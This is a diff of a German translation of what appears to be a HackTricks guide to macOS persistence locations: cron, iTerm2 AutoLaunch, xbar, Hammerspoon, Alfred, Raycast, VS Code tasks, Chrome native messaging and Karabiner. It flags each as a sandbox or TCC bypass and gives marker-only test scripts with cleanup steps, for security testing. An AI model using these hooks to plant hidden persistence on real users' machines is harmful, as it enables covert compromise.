-In einem entbehrlichen Konto lässt sich mit `crontab` ein reiner Markereintrag für den Benutzer installieren und nach der Beobachtung wieder entfernen. Durch `crontab <file>` wird **die gesamte vorhandene Crontab des Kontos ersetzt**. Speichere sie daher und stelle sie wieder her, wenn das Konto nicht entbehrlich ist:<sup>[[10]](#references)</sup>
+In einem Wegwerfkonto kann mit `crontab` ein Benutzer-Cron-Eintrag installiert werden, der lediglich eine Markierung setzt, und nach der Beobachtung wieder entfernt werden. Die Ausführung von `crontab <file>` **ersetzt die gesamte bestehende Crontab des Kontos**. Sichern Sie sie daher und stellen Sie sie anschließend wieder her, falls es sich nicht um ein Wegwerfkonto handelt:<sup>[[10]](#references)</sup>
 
 ```bash
 lab=$(mktemp -d)
@@ -573,24 +573,24 @@ test -e "$lab/ran" && echo 'cron fired'
 
 ### iTerm2
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0002/](https://theevilbit.github.io/beyond/beyond_0002/)<sup>[[11]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0002/](https://theevilbit.github.io/beyond/beyond_0002/)<sup>[[11]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
 - TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
-  - iTerm2 wurden früher TCC-Berechtigungen gewährt
+  - iTerm2 hatte zuvor TCC-Berechtigungen erhalten
 
-#### Speicherorte
+#### <span class="translation-source-anchor" id="locations-2"></span>Speicherorte
 
 - **`~/Library/Application Support/iTerm2/Scripts/AutoLaunch`**
   - **Auslöser**: iTerm2 mit einem geeigneten Python-API-Skript in diesem Ordner starten
 - **`~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt`**
-  - **Auslöser**: iTerm2 starten; der AppleScript-Startup-Hook ist separat dokumentiert
+  - **Auslöser**: iTerm2 starten; der AppleScript-Start-Hook ist separat dokumentiert
 - **`~/Library/Preferences/com.googlecode.iterm2.plist`**
   - **Auslöser**: Eine Sitzung mit dem Profil erstellen, dessen Befehl oder Anfangstext die Payload aufruft
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-8"></span>Beschreibung & Ausnutzung
 
-Der [aktuelle iTerm2-Python-API-Leitfaden](https://iterm2.com/python-api/tutorial/running.html#auto-run-scripts) dokumentiert automatisch ausgeführte **Python**-Skripte in `~/Library/Application Support/iTerm2/Scripts/AutoLaunch`. Er belegt nicht, dass eine beliebige ausführbare `.sh`-Datei in diesem Ordner ausgeführt wird. Speichere für ein Wegwerf-Konto Folgendes als `~/Library/Application Support/iTerm2/Scripts/AutoLaunch/ht-marker.py`:
+Der [aktuelle Leitfaden zur Python-API von iTerm2](https://iterm2.com/python-api/tutorial/running.html#auto-run-scripts) dokumentiert den automatischen Start von **Python**-Skripten in `~/Library/Application Support/iTerm2/Scripts/AutoLaunch`. Er belegt nicht, dass eine beliebige ausführbare `.sh`-Datei in diesem Ordner ausgeführt wird. Für ein temporäres Benutzerkonto speichern Sie Folgendes als `~/Library/Application Support/iTerm2/Scripts/AutoLaunch/ht-marker.py`:
 
 ```python
 import iterm2
@@ -602,21 +602,21 @@ async def main(connection):
 iterm2.run_until_complete(main)
 ```
 
-Der [aktuelle iTerm2-AppleScript-Leitfaden](https://iterm2.com/documentation-scripting.html) dokumentiert separat `~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt`, mit einem Fallback auf das Legacy-Verzeichnis `~/Library/Application Support/iTerm/Scripts/AutoLaunch.scpt`, wenn der moderne Ordner nicht existiert. Ein AppleScript, das nur einen Marker setzt, sieht so aus:
+Der [aktuelle iTerm2-AppleScript-Leitfaden](https://iterm2.com/documentation-scripting.html) dokumentiert `~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt` gesondert und nennt `~/Library/Application Support/iTerm/Scripts/AutoLaunch.scpt` als Fallback für ältere Versionen, wenn der moderne Ordner nicht existiert. Ein AppleScript, das lediglich eine Markierung setzt, lautet:
 
 ```applescript
 do shell script "touch /tmp/iterm2-autolaunchscpt"
 ```
 
-Diese Skriptbeispiele wurden anhand der iTerm2-Dokumentation geprüft und nicht in einer aktiven Desktop-Sitzung ausgeführt. Entferne nach dem Testen in einem Wegwerf-Account das Testskript und `/tmp/ht-iterm-autolaunch-marker` bzw. `/tmp/iterm2-autolaunchscpt`.
+Diese Skriptbeispiele wurden anhand der iTerm2-Dokumentation geprüft, aber nicht in der aktiven Desktop-Sitzung ausgeführt. Entfernen Sie nach dem Test in einem temporären Benutzerkonto das Testskript und `/tmp/ht-iterm-autolaunch-marker` beziehungsweise `/tmp/iterm2-autolaunchscpt`.
 
-Die iTerm2-Einstellungen in **`~/Library/Preferences/com.googlecode.iterm2.plist`** können einen Profilbefehl oder initialen Text festlegen. Letzterer wird in eine Sitzung eingegeben; die Ausführung hängt davon ab, ob eine Shell ihn interpretiert. [Die Profildokumentation von iTerm2](https://iterm2.com/documentation-preferences-profiles-general.html) beschreibt den Befehl, der ausgeführt wird, wenn eine neue Sitzung mit diesem Profil erstellt wird.
+In den iTerm2-Einstellungen unter **`~/Library/Preferences/com.googlecode.iterm2.plist`** lässt sich ein Profilbefehl oder ein Anfangstext festlegen. Letzterer wird in eine Sitzung eingegeben; ob er ausgeführt wird, hängt davon ab, ob eine Shell ihn interpretiert. [Die Profildokumentation von iTerm2](https://iterm2.com/documentation-preferences-profiles-general.html) beschreibt den Befehl, der beim Erstellen einer neuen Sitzung mit diesem Profil ausgeführt wird.
 
 Diese Einstellung lässt sich in den iTerm2-Einstellungen konfigurieren:
 
 <figure><img src="../images/image (37).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Der Befehl wird in den Einstellungen angezeigt:
+Der Befehl wird auch in den Einstellungen angezeigt:
 
 ```bash
 plutil -p com.googlecode.iterm2.plist
@@ -628,25 +628,25 @@ plutil -p com.googlecode.iterm2.plist
       "Initial Text" => "touch /tmp/iterm-start-command"
 ```
 
-Für eine sichere Bewertung sollten Sie das ausgewählte Profil in den iTerm2-Einstellungen prüfen oder eine Kopie seiner Einstellungsdatei lesen. Eine Änderung von `Initial Text` in einem aktiven Profil würde sich auf die Sitzungen eines Benutzers auswirken, daher wurde auf dem Forschungs-Mac keine Einstellung geändert.
+Prüfen Sie für eine sichere Bewertung das ausgewählte Profil in den iTerm2-Einstellungen oder lesen Sie eine Kopie der Einstellungsdatei. Eine Änderung von `Initial Text` in einem aktiven Profil würde sich auf die Sitzungen eines Benutzers auswirken. Deshalb wurden auf dem Forschungs-Mac keine Einstellungen geändert.
 
 ### xbar
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0007/](https://theevilbit.github.io/beyond/beyond_0007/)<sup>[[12]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0007/](https://theevilbit.github.io/beyond/beyond_0007/)<sup>[[12]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
   - xbar muss jedoch installiert sein
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Es fordert Bedienungshilfen-Berechtigungen an
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Es fordert Berechtigungen für Bedienungshilfen an
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-8"></span>Speicherort
 
 - **`~/Library/Application\ Support/xbar/plugins/`**
   - **Auslöser**: Sobald xbar ausgeführt wird
 
-#### Beschreibung
+#### <span class="translation-source-anchor" id="description-1"></span>Beschreibung
 
-Wenn das beliebte Programm [**xbar**](https://github.com/matryer/xbar) installiert ist, lässt sich ein Shell-Skript in **`~/Library/Application\ Support/xbar/plugins/`** schreiben, das beim Start von xbar ausgeführt wird:<sup>[[12]](#references)</sup>
+Wenn das beliebte Programm [**xbar**](https://github.com/matryer/xbar) installiert ist, kann ein Shell-Skript in **`~/Library/Application\ Support/xbar/plugins/`** geschrieben werden, das beim Start von xbar ausgeführt wird:<sup>[[12]](#references)</sup>
 
 ```bash
 cat > "$HOME/Library/Application Support/xbar/plugins/a.sh" << EOF
@@ -658,21 +658,21 @@ chmod +x "$HOME/Library/Application Support/xbar/plugins/a.sh"
 
 ### Hammerspoon
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0008/](https://theevilbit.github.io/beyond/beyond_0008/)<sup>[[13]](#references)</sup>
+**Artikel**: [https://theevilbit.github.io/beyond/beyond_0008/](https://theevilbit.github.io/beyond/beyond_0008/)<sup>[[13]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Hammerspoon muss jedoch installiert sein
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Die App fordert Bedienungshilfen-Berechtigungen an
+  - Dafür muss Hammerspoon jedoch installiert sein
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Es fordert Berechtigungen für Bedienungshilfen an
 
-#### Location
+#### <span class="translation-source-anchor" id="location-9"></span>Speicherort
 
 - **`~/.hammerspoon/init.lua`**
-  - **Trigger**: Sobald Hammerspoon ausgeführt wird
+  - **Auslöser**: Sobald Hammerspoon ausgeführt wird
 
-#### Description
+#### <span class="translation-source-anchor" id="description-2"></span>Beschreibung
 
-[**Hammerspoon**](https://github.com/Hammerspoon/hammerspoon) dient als Automatisierungsplattform für **macOS** und verwendet dafür die **LUA-Skriptsprache**. Besonders hervorzuheben ist, dass sich vollständiger AppleScript-Code integrieren und Shell-Skripte ausführen lassen, wodurch die Skriptfunktionen erheblich erweitert werden.<sup>[[13]](#references)</sup>
+[**Hammerspoon**](https://github.com/Hammerspoon/hammerspoon) dient als Automatisierungsplattform für **macOS** und nutzt für seine Abläufe die **Skriptsprache LUA**. Insbesondere unterstützt es die Einbindung vollständigen AppleScript-Codes und die Ausführung von Shell-Skripten, wodurch seine Skriptfunktionen erheblich erweitert werden.<sup>[[13]](#references)</sup>
 
 Die App sucht nach einer einzelnen Datei, `~/.hammerspoon/init.lua`, und führt das Skript beim Start aus.
 
@@ -685,36 +685,36 @@ EOF
 
 ### BetterTouchTool
 
-- Nützlich, um die sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
   - BetterTouchTool muss jedoch installiert sein
-- TCC-Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Es fordert die Berechtigungen Automation-Shortcuts und Accessibility an
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Es fordert Berechtigungen für Automation-Kurzbefehle und Bedienungshilfen an
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-10"></span>Speicherort
 
-- Eine Skriptdatei, auf die in einem aktivierten BetterTouchTool-Preset **bereits verwiesen wird**, oder die Konfiguration dieses Presets unter `~/Library/Application Support/BetterTouchTool/`. Der genaue Skriptpfad hängt davon ab, wie das Preset konfiguriert wurde.
+- Eine Skriptdatei, auf die ein aktiviertes BetterTouchTool-Preset **bereits verweist**, oder die Konfiguration dieses Presets unter `~/Library/Application Support/BetterTouchTool/`. Der genaue Skriptpfad hängt davon ab, wie das Preset konfiguriert wurde.
 
-[Die Aktionsreferenz von BetterTouchTool](https://docs.folivora.ai/docs/actions/action-definitions/) dokumentiert Shell-Skript- und Hintergrundbefehlsaktionen. Das konfigurierte Tastatur-, Maus-, Touch-, Widget- oder sonstige Ereignis muss eintreten, während das relevante Preset aktiv ist; [die Trigger-Anleitung](https://docs.folivora.ai/docs/configuration/new-trigger/) zeigt diese Zuordnung. Eine beliebige Datei im Application-Support-Verzeichnis ist kein Trigger. Eine bereits konfigurierte Aktion, die ein externes, beschreibbares Skript lädt, ist ein enger gefasstes Schreib-zu-Ausführung-Ziel. Der Code wird unter dem Konto des BetterTouchTool-Benutzers und mit den tatsächlich erteilten macOS-Berechtigungen ausgeführt. BetterTouchTool war auf dem Forschungs-Mac nicht unter `/Applications` vorhanden, daher wurde lokal kein Preset geändert oder ausgeführt.
+[Die Aktionsreferenz von BetterTouchTool](https://docs.folivora.ai/docs/actions/action-definitions/) dokumentiert Aktionen für Shell-Skripte und Hintergrundbefehle. Das konfigurierte Tastatur-, Maus-, Touch-, Widget- oder sonstige Ereignis muss eintreten, während das betreffende Preset aktiv ist; [der Trigger-Leitfaden](https://docs.folivora.ai/docs/configuration/new-trigger/) zeigt diese Verknüpfung. Eine beliebige Datei im Application-Support-Verzeichnis ist kein Trigger. Eine bereits konfigurierte Aktion, die ein externes beschreibbares Skript lädt, ist ein enger gefasstes Ziel für die Ausführung nach einem Schreibzugriff. Der Code wird unter dem Benutzerkonto von BetterTouchTool ausgeführt und unterliegt dessen tatsächlich erteilten macOS-Berechtigungen. Auf dem für die Untersuchung verwendeten Mac war BetterTouchTool nicht unter `/Applications` vorhanden; daher wurde lokal kein Preset geändert oder ausgeführt.
 
 ### Alfred
 
-- Nützlich, um die sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
   - Alfred muss jedoch installiert sein
-- TCC-Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Es fordert die Berechtigungen Automation, Accessibility und sogar Full-Disk-Zugriff an
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Es fordert Berechtigungen für Automation, Bedienungshilfen und sogar Festplattenvollzugriff an
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-11"></span>Speicherort
 
-- Ein Skript oder eine Datei, auf die in einem installierten Alfred-Workflow **bereits verwiesen wird**, oder dieser Workflow innerhalb des vom Benutzer konfigurierten Verzeichnisses `Alfred.alfredpreferences`. Das Einstellungsverzeichnis kann synchronisiert werden und hat keinen festgelegten, universellen Pfad.
+- Ein Skript oder eine Datei, auf das bzw. die ein installierter Alfred-Workflow **bereits verweist**, oder dieser Workflow im konfigurierten `Alfred.alfredpreferences`-Verzeichnis des Benutzers. Das Einstellungsverzeichnis kann synchronisiert werden und hat keinen universell festgelegten Pfad.
 
-[Alfreds Workflow-Anleitung](https://www.alfredapp.com/help/workflows/) beschreibt die Powerpack-Voraussetzung und die Installation über die Benutzeroberfläche. Ein Hotkey, ein Schlüsselwort oder ein anderer konfigurierter Trigger eines installierten Workflows muss ausgelöst werden; [Alfreds Hotkey-Beispiel](https://www.alfredapp.com/help/workflows/triggers/hotkey/creating-a-hotkey-workflow/) zeigt eine Skriptaktion. [Alfreds Umgebungsreferenz](https://www.alfredapp.com/help/workflows/script-environment-variables/) stellt den ausgewählten Einstellungspfad als `alfred_preferences` bereit. Das Ablegen einer nicht registrierten Workflow-Datei in einem beliebigen Verzeichnis belegt nicht, dass sie installiert oder ausgeführt wird. Der Code wird als angemeldeter Alfred-Benutzer mit den tatsächlich erteilten macOS-Berechtigungen ausgeführt. Alfred war auf dem Forschungs-Mac nicht unter `/Applications` vorhanden, daher wurde dieser Pfad ausschließlich anhand der Dokumentation bewertet.
+[Der Workflow-Leitfaden von Alfred](https://www.alfredapp.com/help/workflows/) beschreibt die Voraussetzung eines Powerpack und die Installation über die Benutzeroberfläche. Der Hotkey, das Schlüsselwort oder ein anderer konfigurierter Trigger eines installierten Workflows muss ausgelöst werden; [Alfreds Hotkey-Beispiel](https://www.alfredapp.com/help/workflows/triggers/hotkey/creating-a-hotkey-workflow/) zeigt eine Skriptaktion. [Die Umgebungsreferenz von Alfred](https://www.alfredapp.com/help/workflows/script-environment-variables/) stellt den ausgewählten Einstellungspfad als `alfred_preferences` bereit. Das Ablegen einer nicht registrierten Workflow-Datei in einem beliebigen Verzeichnis belegt nicht, dass sie installiert oder ausgeführt wird. Der Code wird unter dem angemeldeten Alfred-Benutzer und mit dessen tatsächlich erteilten macOS-Berechtigungen ausgeführt. Auf dem für die Untersuchung verwendeten Mac war Alfred nicht unter `/Applications` vorhanden; daher wurde dieser Pfad nur anhand der Dokumentation beurteilt.
 
-### Raycast Script Commands und Extension-Refresh
+### <span class="translation-source-anchor" id="raycast-script-commands-und-extension-refresh"></span><span class="translation-source-anchor" id="raycast-script-commands-and-extension-refresh"></span>Raycast Script Commands und Aktualisierung von Erweiterungen
 
-- **Schreibziel:** Ein ausführbares Skript in einem Verzeichnis, das unter Raycast Settings → Script Commands **bereits hinzugefügt wurde**. Raycast durchsucht kein beliebiges neu erstelltes Verzeichnis. [Raycasts Anleitung zu Script Commands](https://manual.raycast.com/script-commands) beschreibt die Registrierung von Verzeichnissen.
-- **Trigger und Identität:** Ein Benutzer ruft den indizierten Befehl auf, ein konfigurierter Hotkey oder Fallback löst ihn aus, oder Raycast aktualisiert ein `inline`-Skript zu dessen konfiguriertem `@raycast.refreshTime`. Das Skript wird als angemeldeter Raycast-Benutzer über dessen Interpreter ausgeführt. Die [Referenz der Upstream-Metadaten](https://github.com/raycast/script-commands#metadata) beschränkt die automatische Aktualisierung auf Inline-Befehle, und [Raycasts Extension-Manifest](https://github.com/raycast/extensions/blob/main/docs/information/manifest.md) unterstützt separat ein `interval` für installierte `no-view`- oder `menu-bar`-Extension-Befehle. Ein normales Script Command einfach hinzuzufügen, plant keine Ausführung.
+- **Schreibziel:** Ein ausführbares Skript in einem Verzeichnis, das unter Raycast Settings → Script Commands **bereits hinzugefügt** wurde. Raycast durchsucht kein beliebiges neu erstelltes Verzeichnis. [Der Leitfaden zu Raycast Script Commands](https://manual.raycast.com/script-commands) dokumentiert die Registrierung von Verzeichnissen.
+- **Trigger und Identität:** Ein Benutzer ruft den indizierten Befehl auf, ein konfigurierter Hotkey oder Fallback ruft ihn auf, oder Raycast aktualisiert ein `inline`-Skript gemäß dessen konfiguriertem `@raycast.refreshTime`. Das Skript wird über seinen Interpreter unter dem angemeldeten Raycast-Benutzer ausgeführt. [Die Metadatenreferenz des Ursprungsprojekts](https://github.com/raycast/script-commands#metadata) beschränkt die automatische Aktualisierung auf Inline-Befehle, und [das Erweiterungsmanifest von Raycast](https://github.com/raycast/extensions/blob/main/docs/information/manifest.md) unterstützt gesondert ein `interval` für installierte Erweiterungsbefehle vom Typ `no-view` oder `menu-bar`. Das bloße Hinzufügen eines normalen Skriptbefehls plant dessen Ausführung nicht ein.
 
-Für ein Wegwerf-Konto mit einem registrierten Skriptverzeichnis sieht ein Inline-Skript, das nur eine Markierung schreibt, so aus:
+Für ein temporäres Konto mit einem registrierten Skriptverzeichnis sieht ein Inline-Skript, das lediglich eine Markierung setzt, so aus:
 
 ```bash
 #!/bin/bash
@@ -726,15 +726,15 @@ Für ein Wegwerf-Konto mit einem registrierten Skriptverzeichnis sieht ein Inlin
 echo ready
 ```
 
-Speichere sie im registrierten Verzeichnis, mache sie ausführbar und lasse Raycast sie aktualisieren. Entferne anschließend diese Datei und `/tmp/ht-raycast-refresh-marker`. Raycast wurde auf dem Research-Mac nicht unter seinem üblichen Namen in `/Applications` gefunden. Dieser Vorgang ist daher durch Dokumentation belegt und wurde nicht lokal ausgeführt. Für Bedienungshilfen, Automation und Dateizugriffe können weiterhin macOS-Berechtigungsabfragen erscheinen.
+Speichern Sie die Datei im registrierten Verzeichnis, machen Sie sie ausführbar und lassen Sie Raycast sie neu einlesen. Entfernen Sie anschließend diese Datei und `/tmp/ht-raycast-refresh-marker`. Raycast wurde auf dem für die Untersuchung verwendeten Mac nicht unter seinem üblichen `/Applications`-Namen gefunden; diese Beschreibung stützt sich daher auf die Dokumentation und wurde nicht lokal ausgeführt. Berechtigungen für Bedienungshilfen, Automation und Dateizugriff unterliegen weiterhin den Berechtigungsabfragen von macOS.
 
-### Automatische Workspace-Tasks in Visual Studio Code
+### <span class="translation-source-anchor" id="visual-studio-code-automatic-workspace-tasks"></span>Automatische Workspace-Tasks in Visual Studio Code
 
-- **Schreibziel:** `.vscode/tasks.json` in einem Workspace, den der Benutzer öffnen wird.
-- **Auslöser:** Öffnen dieses Workspace in VS Code, jedoch nur, wenn der Ordner als vertrauenswürdig eingestuft ist **und** automatische Tasks zugelassen wurden. In einem nicht vertrauenswürdigen Workspace werden niemals automatische Tasks ausgeführt; bei der Standardeinstellung wird der Benutzer vor dem ersten automatischen Start gefragt. Die [VS-Code-Dokumentation zu Tasks](https://code.visualstudio.com/docs/debugtest/tasks#_run-behavior) und die [Dokumentation zu Workspace Trust](https://code.visualstudio.com/docs/editing/workspaces/workspace-trust) beschreiben beide Voraussetzungen.
-- **Ausführungsidentität:** Das Benutzerkonto von VS Code, über den konfigurierten Task-Prozess. Dies ist eine anwendungsspezifische Ausführung, keine Persistenz beim Login.
+- **Schreibziel:** `.vscode/tasks.json` innerhalb eines Workspace, den der Benutzer öffnen wird.
+- **Auslöser:** Das Öffnen dieses Workspace in VS Code, jedoch nur, wenn dem Ordner vertraut wird **und** automatische Tasks zugelassen wurden. In einem nicht vertrauenswürdigen Workspace werden automatische Tasks niemals ausgeführt; die Standardeinstellung fragt den Benutzer vor der ersten automatischen Ausführung. Die [VS-Code-Dokumentation zu Tasks](https://code.visualstudio.com/docs/debugtest/tasks#_run-behavior) und die [Dokumentation zu Workspace Trust](https://code.visualstudio.com/docs/editing/workspaces/workspace-trust) beschreiben beide Voraussetzungen.
+- **Ausführungsidentität:** Das Benutzerkonto des VS-Code-Benutzers über den konfigurierten Task-Prozess. Dies ist eine anwendungsspezifische Ausführung, keine Persistenz bei der Anmeldung.
 
-Lege in einem **neuen, wegwerfbaren Workspace** diese Task an, die nur eine Markierung erzeugt, und speichere sie in `.vscode/tasks.json`:
+Legen Sie in einem **neuen, temporären Workspace** diesen Task, der lediglich eine Markierung setzt, unter `.vscode/tasks.json` ab:
 
 ```json
 {
@@ -752,15 +752,15 @@ Lege in einem **neuen, wegwerfbaren Workspace** diese Task an, die nur eine Mark
 }
 ```
 
-Nach dem Öffnen des vertrauenswürdigen Workspace und dem Zulassen automatischer Tasks prüfe, ob `.autostart-task-ran` vorhanden ist. Entferne den Task-Eintrag und die Markierungsdatei, um aufzuräumen. **Dies wurde anhand der Microsoft-Dokumentation und des installierten VS Code 1.139.1-Bundles überprüft; es wurde nicht in der aktiven Desktop-Sitzung ausgeführt.**
+Öffnen Sie den vertrauenswürdigen Workspace und lassen Sie automatische Tasks zu. Suchen Sie anschließend nach `.autostart-task-ran`. Entfernen Sie den Task-Eintrag und die Markierung, um aufzuräumen. **Dies wurde anhand der Microsoft-Dokumentation und des installierten VS-Code-1.139.1-Bundles überprüft; es wurde nicht in der aktiven Desktop-Sitzung ausgeführt.**
 
-### Chrome native messaging hosts
+### <span class="translation-source-anchor" id="chrome-native-messaging-hosts"></span>Chrome-Hosts für Native Messaging
 
-- **Schreibziel:** `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/<host-name>.json` für den aktuellen Benutzer oder `/Library/Google/Chrome/NativeMessagingHosts/<host-name>.json` für alle Benutzer (Schreibrechte für Admins erforderlich). Chromium und Chrome for Testing verwenden unterschiedliche Verzeichnisse; siehe [aktuelle Pfadtabelle von Chrome](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging#native-messaging-host-location).
-- **Auslöser:** Eine installierte Chrome-Erweiterung mit der Berechtigung `nativeMessaging` ruft `chrome.runtime.connectNative()` oder `chrome.runtime.sendNativeMessage()` mit dem exakten Hostnamen aus dem Manifest auf. Chrome startet daraufhin die Host-Datei. Das bloße Öffnen von Chrome führt keinen beliebigen neuen native host aus; das Erstellen eines Manifests ohne aufrufende Erweiterung bewirkt nichts. [Chromes Anleitung zu native messaging](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging) beschreibt diesen Handshake.
-- **Ausführungsidentität:** Das Konto des Chrome-Benutzers. Im Manifest muss ein absoluter Pfad zur ausführbaren Datei angegeben und der Ursprung der aufrufenden Erweiterung explizit zugelassen werden.
+- **Schreibziel:** `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/<host-name>.json` für den aktuellen Benutzer oder `/Library/Google/Chrome/NativeMessagingHosts/<host-name>.json` für alle Benutzer (Administratorrechte zum Schreiben erforderlich). Chromium und Chrome for Testing verwenden andere Verzeichnisse; siehe [Chromes aktuelle Pfadtabelle](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging#native-messaging-host-location).
+- **Auslöser:** Eine installierte Chrome-Erweiterung mit der Berechtigung `nativeMessaging` ruft `chrome.runtime.connectNative()` oder `chrome.runtime.sendNativeMessage()` auf und verwendet dabei den exakten Hostnamen aus dem Manifest. Chrome startet daraufhin die ausführbare Datei des Hosts. Das bloße Öffnen von Chrome führt keinen beliebigen neuen nativen Host aus; das Erstellen eines Manifests ohne eine aufrufende Erweiterung bewirkt nichts. [Chromes Leitfaden zu Native Messaging](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging) dokumentiert diesen Ablauf.
+- **Ausführungsidentität:** Das Benutzerkonto, unter dem Chrome ausgeführt wird. Das Manifest muss einen absoluten Pfad zur ausführbaren Datei angeben und den Ursprung der aufrufenden Erweiterung ausdrücklich zulassen.
 
-In einem wegwerfbaren Browserkonto mit einer Test-Erweiterung demonstriert das folgende Dateipaar die Verbindung zwischen Schreiben und Ausführung. Der Dateiname des Manifests muss mit seinem `name` übereinstimmen, und `TEST_EXTENSION_ID` muss durch die tatsächliche ID der Erweiterung ersetzt werden:
+In einem entbehrlichen Browserkonto mit einer Testerweiterung veranschaulicht das folgende Dateipaar den Zusammenhang zwischen Schreiben und Ausführung. Der Dateiname des Manifests muss mit seinem `name` übereinstimmen, und `TEST_EXTENSION_ID` muss durch die tatsächliche ID dieser Erweiterung ersetzt werden:
 
 ```json
 {
@@ -772,7 +772,7 @@ In einem wegwerfbaren Browserkonto mit einer Test-Erweiterung demonstriert das f
 }
 ```
 
-Speichere dieses JSON unter `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/org.hacktricks.marker.json`. Die ausschließlich als Marker dienende ausführbare Datei unter `path` im Manifest kann Folgendes enthalten:
+Speichern Sie dieses JSON als `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/org.hacktricks.marker.json`. Die nur als Marker dienende ausführbare Datei unter `path` im Manifest kann Folgendes enthalten:
 
 ```sh
 #!/bin/sh
@@ -780,15 +780,15 @@ Speichere dieses JSON unter `~/Library/Application Support/Google/Chrome/NativeM
 exit 0
 ```
 
-Nachdem die Test-Extension von ihrem Service Worker oder ihrer Erweiterungsseite aus `chrome.runtime.sendNativeMessage('org.hacktricks.marker', {ping: 1})` aufruft, bestätigt die Markierung, dass der Host gestartet wurde. Dieser minimale Host implementiert nicht das Response-Protokoll von Chrome mit vorangestellter Längenangabe, daher meldet die Extension möglicherweise einen Messaging-Fehler, nachdem die Markierung geschrieben wurde. Entferne zum Aufräumen das Test-Manifest, den Host und die Markierung. Unter macOS 26.5.2 waren die Chrome-App und beide Manifest-Verzeichnisse vorhanden; **das aktive Chrome-Profil wurde weder verändert noch verwendet**.
+Nachdem die Testerweiterung `chrome.runtime.sendNativeMessage('org.hacktricks.marker', {ping: 1})` aus ihrem Service Worker oder von ihrer Erweiterungsseite aufgerufen hat, belegt die Markierungsdatei, dass der Host gestartet wurde. Dieser minimale Host implementiert das Antwortprotokoll von Chrome mit vorangestellter Längenangabe nicht. Daher meldet die Erweiterung möglicherweise einen Messaging-Fehler, nachdem die Markierungsdatei geschrieben wurde. Entfernen Sie zum Aufräumen das Testmanifest, den Host und die Markierungsdatei. Unter macOS 26.5.2 waren die Chrome-App und beide Manifestverzeichnisse vorhanden; **das aktive Chrome-Profil wurde weder verändert noch für den Test verwendet**.
 
-### Karabiner-Elements-Befehle für Tastenereignisse
+### <span class="translation-source-anchor" id="karabiner-elements-befehle-für-tastenereignisse"></span><span class="translation-source-anchor" id="karabiner-elements-key-event-commands"></span>Karabiner-Elements-Befehle bei Tastenereignissen
 
-- **Schreibziel:** `~/.config/karabiner/karabiner.json` in einem Konto, in dem Karabiner-Elements installiert ist und läuft. [Karabiners Anleitung zum Speicherort der Datei](https://karabiner-elements.pqrs.org/docs/json/location/) besagt, dass die App diese Datei überwacht und nach einem Schreibvorgang neu lädt. JSON-Dateien in `assets/complex_modifications` sind lediglich importierbare Voreinstellungen; sie dort abzulegen aktiviert keine Regel.
-- **Auslöser:** Das konfigurierte Tastenereignis, nachdem die Regel aktiviert wurde. Die Referenz zu [`to.shell_command`](https://karabiner-elements.pqrs.org/docs/json/complex-modifications-manipulator-definition/to/shell-command/) beschreibt die Befehlsausführung. Dabei handelt es sich nicht um Codeausführung bei der Anmeldung oder bei jedem Schreibvorgang in eine Datei.
-- **Ausführungsidentität:** Der angemeldete Benutzer, unter dem der Benutzerprozess von Karabiner läuft. Die eigenen Berechtigungen und jeder TCC-Zugriff hängen von der App und ihrer Version ab.
+- **Schreibziel:** `~/.config/karabiner/karabiner.json` in einem Benutzerkonto, in dem Karabiner-Elements installiert ist und läuft. [Karabiners Leitfaden zu Dateispeicherorten](https://karabiner-elements.pqrs.org/docs/json/location/) besagt, dass die App diese Datei überwacht und nach einem Schreibvorgang neu lädt. JSON-Dateien in `assets/complex_modifications` sind lediglich importierbare Voreinstellungen; wenn dort nur eine Datei geschrieben wird, wird dadurch keine Regel aktiviert.
+- **Auslöser:** Das konfigurierte Tastenereignis, nachdem die Regel aktiv ist. Die [`to.shell_command` Referenz](https://karabiner-elements.pqrs.org/docs/json/complex-modifications-manipulator-definition/to/shell-command/) dokumentiert die Ausführung von Befehlen. Es handelt sich nicht um eine Codeausführung bei der Anmeldung oder bei jedem Schreibvorgang auf die Datei.
